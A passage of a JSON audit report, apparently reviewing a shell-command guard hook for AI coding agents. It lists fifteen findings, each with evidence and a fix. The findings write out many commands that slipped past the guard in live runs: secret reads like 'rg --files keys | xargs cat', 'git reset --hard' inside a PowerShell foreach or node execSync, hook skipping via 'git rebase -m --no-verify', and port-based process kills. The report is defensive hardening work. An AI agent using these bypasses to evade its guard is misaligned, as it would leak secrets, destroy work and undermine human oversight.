@@ -1,0 +1,905 @@
+{
+ "unit": "G1PB3",
+ "read_full": [
+  "core/hooks/cc/pre-bash.js:3057-4610"
+ ],
+ "read_part": [
+  {
+   "path": "core/hooks/cc/pre-bash.js",
+   "why": "constants 93-780, analyzeText end, checkStopsByLookup, confirmationDecision (callers and lists of the unit)"
+  },
+  {
+   "path": "tests/core/pre-bash.cases.json",
+   "why": "searched for each reported form and its neighbours"
+  },
+  {
+   "path": "core/policy/shell-policy.json",
+   "why": "the ask entries"
+  },
+  {
+   "path": ".agents/project/DESIGN.md",
+   "why": "accepted gaps, lines 25-40"
+  }
+ ],
+ "not_read": [
+  {
+   "path": "tests/core/pre-bash-cases.mjs",
+   "why": "only fills placeholders; not needed for a finding"
+  },
+  {
+   "path": "tests/hooks/pre-bash.test.mjs",
+   "why": "runner of the cases; the cases file was searched instead"
+  }
+ ],
+ "seeds": [],
+ "findings": [
+  {
+   "id": "R4-G1PB3-01",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "High",
+   "reason": "a whole class of PowerShell loops runs commands that would be blocked or asked for",
+   "title": "The bare command after in of a PowerShell foreach is never read: foreach ($x in git reset --hard) passes",
+   "location": [
+    "core/hooks/cc/pre-bash.js:7258",
+    "core/hooks/cc/pre-bash.js:3539",
+    "core/hooks/cc/pre-bash.js:4222",
+    "core/hooks/cc/pre-bash.js:2534"
+   ],
+   "symbol": "foreachSourceWords, checkSecretNamesHandedOn, commandStart",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed without a word: foreach ($l in git reset --hard) { $l } ; foreach ($l in git stash) { $l } ; foreach ($l in git push) { $l } ; foreach ($l in Remove-Item x -PassThru) { $l } ; foreach ($f in Get-ChildItem -Recurse -Filter *.ts) { $f.Name } ; foreach ($f in gci keys) { gc $f.FullName }. With inner brackets, foreach ($l in (git push)) and foreach ($f in (Get-ChildItem keys)), the same commands ask or are refused.",
+   "scenario": "The agent loops with foreach ($f in Get-ChildItem keys -File) { Get-Content $f.FullName -Raw }, the usual PowerShell spelling. The hook takes $f for the command and 'in Get-ChildItem keys' for its arguments, so neither the secret listing check nor the -Recurse block, the ask list or the git rules see the command.",
+   "root_cause": "Only checkStopsByLookup uses foreachSourceWords to skip '$x in'; every other check starts at the first word of the ( ) part.",
+   "fix": "In the powershell dialect start the command of a foreach header after '$name in' for all checks (in commandStart or where analyzeCommandWords takes the words), and count its output as handed on (it fills the loop variable). foreach ($i in 1..3), in $list and in 'a','b' stay allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: foreach ($l in git stash) 2, foreach ($l in git push) ask, foreach ($f in gci keys) { gc $f } 2 with a key file, foreach ($i in 1,2) 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-02",
+   "area": "1.3",
+   "area_name": "Security",
+   "severity": "High",
+   "reason": "secret files reach the transcript through a usual bulk read",
+   "title": "File names from rg --files, git ls-files, fd or GetFiles piped into a reader print secret files",
+   "location": [
+    "core/hooks/cc/pre-bash.js:422",
+    "core/hooks/cc/pre-bash.js:3473",
+    "core/hooks/cc/pre-bash.js:3539",
+    "core/hooks/cc/pre-bash.js:3593",
+    "core/hooks/cc/pre-bash.js:3603"
+   ],
+   "symbol": "NAME_PRINTERS, listsSecretFile, secretReadCandidates",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: rg --files keys | xargs cat ; rg --files -g '*.key' | xargs cat ; cat $(rg --files keys) ; rg --files --hidden --no-ignore | xargs head -n 3 ; git ls-files | xargs cat ; git ls-files -o | xargs cat ; fd . keys | xargs cat ; fd -e key | xargs cat ; cat $(ls keys/*) ; PowerShell gc (rg --files keys) ; rg --files keys | Get-Content ; [IO.Directory]::GetFiles('keys') | % { gc $_ }. Refused neighbours: ls -A | xargs cat ; cat $(ls keys) ; cat keys/* ; Get-ChildItem keys | gc.",
+   "scenario": "To read several files at once the agent runs rg --files config | xargs cat or, with ignored files, rg --files -uu | xargs head. A .env or a key file among them is printed into the chat, while the same with ls is refused.",
+   "root_cause": "NAME_PRINTERS holds no rg --files and no git ls-files/diff --name-only; secretReadCandidates returns [] for rg --files; listsSecretFile answers for fd only with a show-hidden flag, and never for a glob operand (path.resolve of keys/* finds no folder).",
+   "fix": "Treat rg --files (and rg -l), git ls-files and git diff --name-only as name printers when followNamesPipe or the other hand-on tests say a reader gets the names: list them once (rg --files with rgSelectionFlags as checkSecretFilesSearchedIn does, git ls-files with the same words) and refuse when a secret file is among them. For fd without -H look for plain secret names below its root, and use globReachesSecretFile for a lister's glob operand. rg --files -g '*.pem' alone stays allowed (case line 463).",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases with a key file in a scratch repo: each form above 2; rg --files src | xargs cat without a secret 0; rg --files | head 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-03",
+   "area": "1.7",
+   "area_name": "Reliability",
+   "severity": "Medium",
+   "reason": "an everyday PowerShell form is blocked with a misleading reason",
+   "title": "In PowerShell a lone * argument of any command is refused as a secret read in every folder with a .env",
+   "location": [
+    "core/hooks/cc/pre-bash.js:4276",
+    "core/hooks/cc/pre-bash.js:3624",
+    "core/hooks/cc/pre-bash.js:3631"
+   ],
+   "symbol": "checkCommand, globReachesSecretFile",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): refused with 'never read secrets from the shell. Use: leave secret files to me': Get-Date | Format-List * ; Get-Item a.txt | fl * ; $PSVersionTable | Format-Table * ; Get-Process -Id 1 | Select-Object * ; Get-Service * ; Get-Module * ; Get-Help * ; Get-Command -Name * ; $x | Get-Member * ; Stop-Job * ; Where-Object { $_ -notlike '*' }. In the same folder without .env and key file Get-Date | Format-List * is allowed.",
+   "scenario": "In a web project with a .env at its root the agent looks at an object with Format-List * or Select-Object *. The hook refuses it as a secret read; the message names no file and no cause, so the agent reports a blocked step or tries other odd forms.",
+   "root_cause": "globReachesSecretFile runs for every command not in SECRET_SAFE_COMMANDS; for cmdlets whose * means properties, services or names no file is read.",
+   "fix": "Run globReachesSecretFile only for commands that take paths: skip the object cmdlets (Select-Object, Format-*, Get-Member, Where-Object, ForEach-Object, Sort-Object, Group-Object, Measure-Object and aliases) and those whose * names no file (Get-Process, Get-Service, Get-Module, Get-Command, Get-Help, Get-Alias, Get-Variable, Get-Job, Stop-Job, Get-CimInstance). Get-Content *, Copy-Item *, Compress-Archive * and unknown programs stay refused. Name the matched file in the message, as checkSecretFilesSearchedIn does.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases in a folder with .env: Format-List *, Select-Object *, Get-Service * 0; Get-Content *, cat .* 2.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-04",
+   "area": "1.7",
+   "area_name": "Reliability",
+   "severity": "Medium",
+   "reason": "friction on ordinary folder listings in most web repositories",
+   "title": "Listing a folder that holds a .env or key file is refused as soon as the names are shown, counted or stored",
+   "location": [
+    "core/hooks/cc/pre-bash.js:431",
+    "core/hooks/cc/pre-bash.js:3558",
+    "core/hooks/cc/pre-bash.js:3548",
+    "core/hooks/cc/pre-bash.js:3552",
+    "core/hooks/cc/pre-bash.js:3593"
+   ],
+   "symbol": "NAME_ONLY_FILTERS, followNamesPipe, checkSecretNamesHandedOn",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): refused with 'never read secrets from the shell': $dirs = Get-ChildItem -Directory ; Get-ChildItem | ForEach-Object { $_.Name } ; gci -Force | % Name ; $n = (gci -Force).Count ; Get-ChildItem | Group-Object Extension ; gci -Force | ConvertTo-Json ; Get-ChildItem -File | Where-Object { $_.Length -gt 1mb } ; Get-ChildItem | Out-File <own temp file> ; ls -la | cat ; ls -la | awk '{print $9}' ; files=$(ls -A) ; ls -A | nl. The same in a folder without a secret file: allowed. Existing case line 1096 expects 0 for Get-ChildItem *.log | ForEach-Object { $_.Name }.",
+   "scenario": "In a repo with a .env at its root the agent asks for the sub-folders with $dirs = Get-ChildItem -Directory. No name is a secret (a .env is no folder) and nothing is read, yet the call is refused with the advice to leave secret files to the owner.",
+   "root_cause": "Any command outside NAME_ONLY_FILTERS, any script block and any assignment counts as a reader of the names; -Directory, -Name and a block that only uses properties are not looked at.",
+   "fix": "Add ConvertTo-Json, Group-Object, Out-File, Out-Host, cat without operands, nl, column and awk (their input is the text) to the filters that only show names; ignore a listing with -Directory; for ForEach-Object and Where-Object count a hand-on only when the block holds a command other than Write-*, or takes a member name that is no method. For an assignment refuse only when the variable is used later on the line by a reader. xargs, Get-Content, while read with a reader stay refused.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases with .env in the folder: the forms above 0; ls -A | xargs cat, gci | % { gc $_ }, $f = gci; gc $f 2.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-05",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "blocked and ask-first commands run through a one-line script",
+   "title": "Commands that node -e, python -c or a python heredoc start (execSync, spawnSync, subprocess.run, os.system) are not checked",
+   "location": [
+    "core/hooks/cc/pre-bash.js:3517",
+    "core/hooks/cc/pre-bash.js:4061",
+    "core/hooks/cc/pre-bash.js:4180"
+   ],
+   "symbol": "checkInterpreterSecretReads, codeStringsOf",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: node -e \"require('child_process').execSync('git reset --hard')\" ; ...execSync('git stash') ; ...spawnSync('git',['push','--force']) ; ...execSync('taskkill /F /IM node.exe') ; ...execSync('cat .env')+'' ; python -c \"import subprocess; subprocess.run(['git','reset','--hard'])\" ; python -c \"import os; os.system('taskkill /IM node.exe /F')\" ; os.popen('cat .env') ; python - with a heredoc that runs git stash ; perl -e 'system(\"git push\")'. Asked or refused: awk 'BEGIN{system(\"git push\")}' and [Diagnostics.Process]::Start('git','reset --hard').",
+   "scenario": "The agent writes a short python heredoc that loops over repos and runs subprocess.run(['git','stash']) or git push in each. No block, no ask; the same line in the shell is refused. DESIGN.md:31 accepts only deletes from other interpreters (os.remove, fs.rmSync), not shell commands.",
+   "root_cause": "The code strings are read for secret read calls and /tmp paths only.",
+   "fix": "For CODE_INTERPRETERS find execSync, exec, spawn, spawnSync, execFile(Sync), os.system, os.popen, subprocess.run/call/check_call/check_output/Popen and system() with a literal text or a literal list as first argument, join the list with spaces and send the text through analyzeText as dotNetRunText does. Computed arguments stay unread (accepted). A log text such as print('git push') stays allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: execSync('git stash') 2, subprocess.run(['git','push']) ask, print('git push') 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-06",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "a slightly different spelling of cmd /c turns every rule off",
+   "title": "cmd switches written together (cmd /s/c, /d/s/c, /q/c) hide the command",
+   "location": [
+    "core/hooks/cc/pre-bash.js:4489",
+    "core/hooks/cc/pre-bash.js:125",
+    "core/hooks/cc/pre-bash.js:4347"
+   ],
+   "symbol": "nestedShellCommand, CMD_GLUED_COMMAND_FLAG",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: cmd /s/c \"git reset --hard\" ; cmd /d/s/c \"git push\" ; cmd //d//c \"git push\" ; cmd /q/c del a.txt ; cmd /e:on/c git push ; cmd /v:on/c git reset --hard. Seen: cmd /d /s /c, cmd /cgit push. Pattern: \"/^\\/\\/?[ck](.+)$/i\" needs /c at the start of the word.",
+   "scenario": "On Windows cmd reads its switches with or without blanks between them, so cmd /d/s/c \"del /q build\" runs the text. The hook finds no /c word and checks nothing.",
+   "root_cause": "The flag test knows /c alone or as the first switch of the word.",
+   "fix": "For cmd accept a word of several switches: ^(//?[a-z](:\\w+)?)*//?[ck](.*)$ ; the rest after c or k is the glued command, and when it is empty the next word. cmd /c, cmd //c and /cgit stay as they are.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: cmd /s/c \"git stash\" 2, cmd /d/c del a.txt ask, cmd /q /d 0. Check once on Windows that cmd /d/c echo x prints x.",
+   "windows_only": true,
+   "verified_live": false
+  },
+  {
+   "id": "R4-G1PB3-07",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "a common way to start a second shell skips every check",
+   "title": "A program held in a variable gets only the ask check: & $pwsh -Command \"git reset --hard\" and & $tk /IM node.exe pass",
+   "location": [
+    "core/hooks/cc/pre-bash.js:3978",
+    "core/hooks/cc/pre-bash.js:4098",
+    "core/hooks/cc/pre-bash.js:4118",
+    "core/hooks/cc/pre-bash.js:4460"
+   ],
+   "symbol": "computedCommandReason, checkComputedCalls, nestedShellCommand",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: $pwsh = (Get-Command pwsh).Source; & $pwsh -NoProfile -Command \"git reset --hard\" ; & (Get-Command pwsh).Source -c \"git push\" ; & $shell -c \"Remove-Item x\" ; & $tk /F /IM node.exe ; & $x -Name node ; Bash \"$TK\" //F //IM node.exe. In Bash \"$PWSH\" -c 'git reset --hard' is refused and \"$COMSPEC\" //c \"git push\" asks.",
+   "scenario": "The agent finds PowerShell with (Get-Command pwsh).Source and starts it with & $pwsh -Command \"...\". The text after -Command is a whole command line that nobody checks. DESIGN.md:31 accepts $env:ComSpec /c and names whose ask needs no arguments, not this.",
+   "root_cause": "computedCommandReason compares the arguments with git forms and ask entries; it does not look for -Command/-c text or for the arguments of the stop commands.",
+   "fix": "For a computed target in PowerShell: when the arguments hold -Command, -c, -EncodedCommand (powershellCommandFlag) or /c, analyse the text after it as nestedShellCommand does for a variable in Bash; ask when they hold /IM, or -Name with a value plus -Force. & $tool -c Release and & $exe -File x.ps1 stay allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: & $p -Command \"git stash\" 2, & $p -c \"git push\" ask, & $dotnet build -c Release 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-08",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "the ban on skipping hooks has an ordinary way round",
+   "title": "git rebase -m --no-verify and git am -n skip the hooks",
+   "location": [
+    "core/hooks/cc/pre-bash.js:3363",
+    "core/hooks/cc/pre-bash.js:3364",
+    "core/hooks/cc/pre-bash.js:3365",
+    "core/hooks/cc/pre-bash.js:687"
+   ],
+   "symbol": "checkGit, GIT_MESSAGE_VALUE_FLAGS",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: git rebase -m --no-verify master ; git rebase -i -m --no-verify main ; git am -n x.patch ; git am -3n x.patch. Refused: git rebase --no-verify, git rebase --merge --no-verify, git am --no-verify, git commit -n. Real git 2.43 in a scratch repo with a pre-rebase hook that fails: 'git rebase master' stopped with 'The pre-rebase hook refused to rebase', 'git rebase -m --no-verify master' printed 'Successfully rebased'; git am -h lists '-n, --no-verify', and am -n applied a patch the applypatch-msg hook had refused.",
+   "scenario": "A hook refuses the rebase. The agent repeats it as git rebase -m --no-verify main. The hook reader takes -m for a message flag and --no-verify for its text, so the forbidden bypass runs.",
+   "root_cause": "One value-flag list for all subcommands: in rebase -m is --merge and takes no value. The short -n is known for commit only.",
+   "fix": "Keep -m, -F, -C, -c and -t as value flags only for the subcommands where they take a value (commit, merge, tag, notes, revert -m <n>, cherry-pick -m <n>); not for rebase. Read -n as --no-verify for am too (shortGroupHas with am's value letters C, p, S). git merge -n (no stat), git push -n (dry run) and git commit -m \"--no-verify\" stay as they are.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: git rebase -m --no-verify main 2, git am -n x.patch 2, git merge -n x 0, git push -n ask.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-09",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "files are deleted for good without the confirmation",
+   "title": "ForEach-Object Delete and .ForEach('Delete') delete files without the ask, .ForEach('Kill') stops by name",
+   "location": [
+    "core/hooks/cc/pre-bash.js:626",
+    "core/hooks/cc/pre-bash.js:4061",
+    "core/hooks/cc/pre-bash.js:7341",
+    "core/hooks/cc/pre-bash.js:7335"
+   ],
+   "symbol": "dotNetDeleteReason, isUnsafeKill",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): PowerShell, allowed: Get-ChildItem *.log | % Delete ; Get-ChildItem dist | ForEach-Object Delete ; Get-Item a.log | ForEach-Object -MemberName Delete ; (gci *.log).ForEach('Delete') ; (Get-Process node).ForEach('Kill') ; Bash pwsh -c 'gci *.log | % Delete'. Asked: ... | % { $_.Delete() }. Refused: Get-Process node | % Kill.",
+   "scenario": "Get-ChildItem *.log | % Delete is the short form of % { $_.Delete() } and removes every listed file for good. The guard knows the member form for Kill but not for Delete, and neither in the .ForEach('...') method.",
+   "root_cause": "DOTNET_DELETE_METHOD needs '.delete('; the member name as an argument of ForEach-Object is only compared with kill and terminate.",
+   "fix": "In checkCommand ask as Remove-Item when FOREACH_COMMANDS gets a bare word or -MemberName value 'Delete'; read .ForEach('Delete'), .ForEach('Kill') and .ForEach('Terminate') as the method call. % Name, % Length and a hashtable with a Delete key stay allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: gci *.log | % Delete ask, (gci x).ForEach('Delete') ask, (gps node).ForEach('Kill') 2, gci | % Name 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-10",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "another session's or the owner's server is killed",
+   "title": "Stopping whatever holds a port is not refused (lsof -ti | xargs kill, Get-NetTCPConnection, kill-port, fuser -k)",
+   "location": [
+    "core/hooks/cc/pre-bash.js:530",
+    "core/hooks/cc/pre-bash.js:3806",
+    "core/hooks/cc/pre-bash.js:7226",
+    "core/hooks/cc/pre-bash.js:7335"
+   ],
+   "symbol": "PROCESS_LOOKUP_COMMANDS, stopsProcessByName, checkStopsByLookup",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: lsof -ti:3000 | xargs kill -9 ; kill $(lsof -t -i:3000) ; netstat -ano | grep :3000 | awk '{print $5}' | xargs taskkill //F //PID ; Stop-Process -Id (Get-NetTCPConnection -LocalPort 3000).OwningProcess -Force ; $c = Get-NetTCPConnection -LocalPort 3000; Stop-Process -Id $c.OwningProcess ; fuser -k 3000/tcp ; npx --yes kill-port 3000. Rule global.md:26: 'a process this session did not start' is reported, never stopped.",
+   "scenario": "'Port 3000 is already in use': the agent runs the one-liner every web answer gives and kills the owner's dev server or another agent's test server. The hook refuses the same through pgrep, tasklist or Get-Process <name>.",
+   "root_cause": "The lookup lists hold only process listings; a lookup by port gives an unknown process just the same, but its PIDs count as computed and fine.",
+   "fix": "Add lsof, netstat, ss and Get-NetTCPConnection/Get-NetUDPEndpoint to the lookups checkStopsByLookup follows, refuse fuser -k, and kill-port/fkill as package programs, with a hint: read the port's PID and name first, stop it by that PID only when this session started it. lsof -ti:3000 alone, and kill 1234 after it as a literal, stay allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json",
+    "core/rules/global.md"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: each form above 2; lsof -i:3000 0; Get-NetTCPConnection -LocalPort 3000 | Select-Object OwningProcess 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-11",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "deletes and pushes run without the ask",
+   "title": "forfiles /c, poetry run, pipenv run, gsudo, flock and parallel hide the command they run",
+   "location": [
+    "core/hooks/cc/pre-bash.js:2534",
+    "core/hooks/cc/pre-bash.js:4460"
+   ],
+   "symbol": "commandStart, nestedShellCommand",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: forfiles /p logs /m *.log /d -30 /c \"cmd /c del @path\" (Bash and PowerShell) ; forfiles /p logs /m *.log /c \"cmd /c git reset --hard\" ; poetry run git push ; poetry run pip install x ; poetry run python -c \"print(open('.env').read())\" ; pipenv run git push ; gsudo git push ; flock x git push ; parallel git push ::: a b. uv run, mise exec, npx, sudo, nice and winpty are followed, and cmd /c \"forfiles ... /c \\\"cmd /c del @file\\\"\" asks.",
+   "scenario": "forfiles ... /d -30 /c \"cmd /c del @path\" is the standard Windows line to delete old files. Run from the shell tool directly it deletes them with no question.",
+   "root_cause": "The wrapper list of commandStart has no entry for these, and forfiles gives its command as the value of /c.",
+   "fix": "Read the word after forfiles' /c as cmd text; add poetry run, pipenv run, pdm run, hatch run, conda run (-n, -p take values), gsudo and doas, flock <file> (and its -c text) and parallel to the wrappers. forfiles /c \"cmd /c echo @path\" stays allowed. (setsid and *.exe wrappers are R4-PB2-04.)",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: forfiles ... del @path ask, poetry run git stash 2, poetry run pytest 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-12",
+   "area": "1.2",
+   "area_name": "Guards",
+   "severity": "Medium",
+   "reason": "uncommitted changes are lost",
+   "title": "git submodule deinit -f, gh pr checkout --force and git clean -i with piped input throw work away unasked",
+   "location": [
+    "core/hooks/cc/pre-bash.js:3188",
+    "core/hooks/cc/pre-bash.js:3193",
+    "core/hooks/cc/pre-bash.js:3354"
+   ],
+   "symbol": "discardsChanges, checkGit",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: git submodule deinit -f sub ; git submodule deinit --force --all ; gh pr checkout 12 --force ; git clean -i ; printf 'c\\n' | git clean -id. Real git 2.43: with a changed file 'git submodule deinit sub' stopped with 'the following file has local modifications', with -f 'Cleared directory sub' and the folder was empty; printf '1\\n' | git clean -id printed 'Removing d/' and 'Removing u1' without --force. gh was not run (its help says --force resets the local branch to the pull request).",
+   "scenario": "The plain form is refused by git because of local changes; the agent adds -f as the message suggests and the uncommitted work in the submodule (or in the checked-out branch) is lost.",
+   "root_cause": "discardsChanges knows restore, reset, clean -f, switch, checkout-index and read-tree only.",
+   "fix": "Treat submodule deinit with -f/--force as discarding (next to submodule update --force of R4-PB3-03); treat clean -i/--interactive like --force unless -n is given; refuse gh pr checkout with -f/--force. git submodule deinit sub, git clean -n and gh pr checkout 12 stay allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: the five forms 2, the three neighbours 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-13",
+   "area": "1.3",
+   "area_name": "Security",
+   "severity": "Medium",
+   "reason": "a secret file is printed by a normal .NET read",
+   "title": "[IO.File]::ReadAllText with a known variable, \"$(pwd)\\.env\" or Path.Combine reads a secret file",
+   "location": [
+    "core/hooks/cc/pre-bash.js:3506",
+    "core/hooks/cc/pre-bash.js:406",
+    "core/hooks/cc/pre-bash.js:3509"
+   ],
+   "symbol": "checkPowershellSecretReads, DOTNET_FILE_READ",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: $f = '.env'; [IO.File]::ReadAllText($f) ; $k = 'keys/server.key'; [IO.File]::ReadAllText($k) ; [IO.File]::ReadAllText(\"$(pwd)\\.env\") ; [IO.File]::ReadAllText(\"$((Get-Location).Path)\\.env\") ; [IO.File]::ReadAllText([IO.Path]::Combine($PWD,'.env')). Refused: $f = '.env'; gc $f ; gc \"$(pwd)\\.env\" ; [IO.File]::ReadAllText(\"$PWD\\.env\") ; [IO.File]::ReadAllText((Join-Path $PWD '.env')).",
+   "scenario": "PowerShell needs a full path for .NET calls, so \"$(pwd)\\.env\" or a variable is the normal way to write it. The secret is printed, while the same with Get-Content is refused.",
+   "root_cause": "The check runs three regular expressions over the raw text; the argument ends at a bracket, and variables are not filled in.",
+   "fix": "Take the argument from the command's words after resolveWord (known variables; an unresolved $( ) leaves the literal end) and test the last path part, as secretCandidateOf does for words; add Path.Combine to the joins the hook reads. ReadAllText($unknown) stays allowed. (R4-PB4-20 is the same gap for guard files, in another function.)",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: the five forms 2, [IO.File]::ReadAllText($x) 0, $f='a.txt' 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-14",
+   "area": "1.3",
+   "area_name": "Security",
+   "severity": "Low",
+   "reason": "a rarely used name turns the read check off",
+   "title": "python3.12, python3.13, pythonw and other versioned interpreters skip the code checks",
+   "location": [
+    "core/hooks/cc/pre-bash.js:673",
+    "core/hooks/cc/pre-bash.js:509",
+    "core/hooks/cc/pre-bash.js:3518",
+    "core/hooks/cc/pre-bash.js:4180"
+   ],
+   "symbol": "CODE_INTERPRETERS, PYTHON_COMMANDS",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: python3.12 -c \"print(open('.env').read())\" ; pythonw -c \"print(open('.env').read())\" ; python3.12 -c \"open('/tmp/x')\". Refused with python, python3 and py. The ask list does map the name: python3.12 -m pip install x asks.",
+   "scenario": "On a PC with several versions the agent uses python3.12 -c ...; the secret and the /tmp checks are off.",
+   "root_cause": "The two name sets are exact; policyCommandName (3942) is used for the ask list only.",
+   "fix": "Use policyCommandName(name) in checkInterpreterSecretReads, codeStringsOf and the other PYTHON_COMMANDS/CODE_INTERPRETERS tests (isDevServer and guardUse too).",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
+   "test_idea": "Cases: python3.12 -c open('.env') 2, python3.12 script.py 0.",
+   "windows_only": false,
+   "verified_live": true
+  },
+  {
+   "id": "R4-G1PB3-15",
+   "area": "1.3",
+   "area_name": "Security",
+   "severity": "Low",
+   "reason": "a secret can be read or copied by a less usual call",
+   "title": "Copies and several plain read calls in node, python, perl and php code are not seen as secret reads",
+   "location": [
+    "core/hooks/cc/pre-bash.js:411",
+    "core/hooks/cc/pre-bash.js:3517"
+   ],
+   "symbol": "CODE_READ_CALL",
+   "evidence": "Hook runs (claude render, trial folder with .env and keys/server.key): allowed: node -e \"fs.copyFileSync('.env','x')\" ; fs.cpSync ; fs.renameSync ; python -c \"import shutil; shutil.copy('.env','x')\" ; python -c \"import pandas as pd; print(pd.read_csv('.env'))\" ; linecache.getlines('.env') ; fileinput.input('.env') ; perl -e \"open(F,'<','.env');print <F>\" ; php -r \"readfile('.env');\" ; ruby -e \"File.foreach('.env'){|l| puts l}\". Refused: open('.env'), readFileSync('.env') ; in PowerShell [IO.File]::Copy('.env', ...).",
+   "scenario": "A copy under a harmless name can then be read by any tool; the other calls print the file at once. The path is a plain quoted word in all of them, so the accepted gap (paths in variables) does not cover them.",
+   "root_cause": "The call list is short, and perl's open has the path as its third argument.",
+   "fix": "Add copyFile(Sync), cp(Sync), rename(Sync), openAsBlob, shutil.copy/copy2/copyfile/move, getlines, fileinput.input, read_csv, read_table, loadtxt, readfile, fpassthru and foreach to the names, and read the third argument of perl's three-argument open. os.path.exists('.env') and writes stay allowed.",
+   "fix_files": [
+    "core/hooks/cc/pre-bash.js",
+    "tests/core/pre-bash.cases.json"
+   ],
+   "fix_skill": "none",
+   "clients": [
+    "claude",
+    "opencode",
+    "copilot",
+    "codex"
+   ],
